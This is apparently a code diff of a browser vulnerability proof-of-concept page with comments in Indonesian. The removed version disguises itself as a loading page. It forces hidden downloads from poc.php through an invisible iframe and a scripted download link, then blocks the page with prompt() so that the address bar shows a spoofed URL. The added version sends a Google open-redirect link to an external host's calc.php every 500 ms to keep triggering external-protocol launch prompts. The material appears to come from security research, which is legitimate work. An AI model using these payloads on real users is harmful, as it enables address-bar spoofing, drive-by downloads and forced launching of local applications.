@@ -1,69 +1,21 @@
-<!DOCTYPE html>
-<html lang="id">
+<!doctype html>
+<html>
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Memuat...</title>
-    <style>
-        body { font-family: sans-serif; text-align: center; padding-top: 80px; }
-        .spinner { font-size: 48px; animation: spin 1s linear infinite; display: inline-block; }
-        @keyframes spin { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
-    </style>
+    <style>html { font-family: sans-serif; }</style>
 </head>
 <body>
-    <div class="spinner">⏳</div>
-    <h1>Memuat, mohon tunggu...</h1>
-    <p>Jangan tutup halaman ini.</p>
-
-    <!-- Iframe tersembunyi: menampung request ke poc.php tanpa mengubah address bar -->
-    <iframe id="dlFrame" style="display:none;"></iframe>
-
+    <h1>Client-side redirect by target + Server-side redirect by attacker (calc) via iframe for repeated prompts</h1>
+    <p>Repeated prompts work automatically.</p>
+    <iframe id="calcFrame" style="width:1px;height:1px;"></iframe>
     <script>
-    (function () {
-        // ============================================================
-        // LANGKAH 1: Picu unduhan otomatis via iframe tersembunyi
-        // Address bar TIDAK berubah karena request terjadi di dalam iframe.
-        // ============================================================
-        setTimeout(function () {
-            var frame = document.getElementById('dlFrame');
-            // ?delay=8 membuat server poc.php menahan respons selama 8 detik
-            frame.src = 'poc.php?delay=8';
-        }, 100);
+        var show = () => {
+            // URL di google.com yang melakukan redirect ke attacker.com/calc.php
+            // (Dalam PoC asli, ini adalah URL google.com/url?q=... yang valid)
+            calcFrame.src = 'https://www.google.com/url?q=https%3A%2F%2Faogarantiza.com%2Ffirefox%2Fexternal-protocol%2Fcalc.php&sa=D&sntz=1&usg=AFQjCNEoF7jt2NHEpoTRgtZbbx8F6Na1Gg';
+        }
 
-        // ============================================================
-        // LANGKAH 2: Pemicu unduhan kedua via <a download> + click()
-        // Sebagai fallback jika iframe diblokir.
-        // ============================================================
-        setTimeout(function () {
-            var a = document.createElement('a');
-            a.href = 'poc.php?delay=0';
-            a.download = 'poc.txt';
-            a.style.display = 'none';
-            document.body.appendChild(a);
-            a.click();
-            document.body.removeChild(a);
-        }, 300);
-
-        // ============================================================
-        // LANGKAH 3: Blokir thread utama dengan prompt()
-        // Selama prompt terbuka, JavaScript berhenti, tetapi
-        // request unduhan di iframe tetap berjalan di latar belakang.
-        // ============================================================
-        setTimeout(function () {
-            // Prompt ini memblokir thread renderer.
-            // Pada browser rentan, address bar bisa "terjebak" di URL saat ini
-            // (misalnya URL /goto Google) selama prompt terbuka.
-            prompt('Memuat data keamanan... tekan OK untuk melanjutkan.', 'OK');
-        }, 500);
-
-        // ============================================================
-        // LANGKAH 4 (Opsional): Loop prompt untuk mempertahankan blokir
-        // ============================================================
-        // setTimeout(function keepBlocking() {
-        //     prompt('Masih memuat... tekan OK.');
-        //     setTimeout(keepBlocking, 0);
-        // }, 600);
-    })();
+        show()
+        setInterval(show, 500); // Memicu ulang prompt setiap 500ms
     </script>
 </body>
 </html>
